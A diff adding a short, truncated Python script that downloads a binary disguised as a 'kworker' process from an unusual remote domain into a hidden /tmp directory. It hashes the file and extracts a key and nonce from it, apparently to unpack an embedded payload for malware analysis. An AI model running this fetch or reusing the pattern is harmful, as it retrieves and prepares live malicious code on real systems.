@@ -1,0 +1,15 @@
+import os,subprocess,hashlib,struct,binascii
+D='/tmp/.w96old3-1096833'
+def sh(c):
+ p=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT);return p.communicate()[0]
+def P(*a):print(' '.join(str(x) for x in a))
+if not os.path.isdir(D):os.makedirs(D)
+os.chdir(D)
+P(sh('curl -s -m 240 -o s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e;echo DRC=$?;ls -l s.bin'))
+b=open('s.bin','rb').read()
+P('SZ',len(b),'SHA',hashlib.sha256(b).hexdigest())
+ho=struct.unpack('<I',b[-8:-4])[0]
+h=b[ho:ho+0x5c]
+fc=struct.unpack('<I',h[12:16])[0];f4c=struct.unpack('<I',h[0x4c:0x50])[0]
+key=b[0x5160:0x5180];nonce=h[0x10:0x1c]
+off=ho-fc-f4c
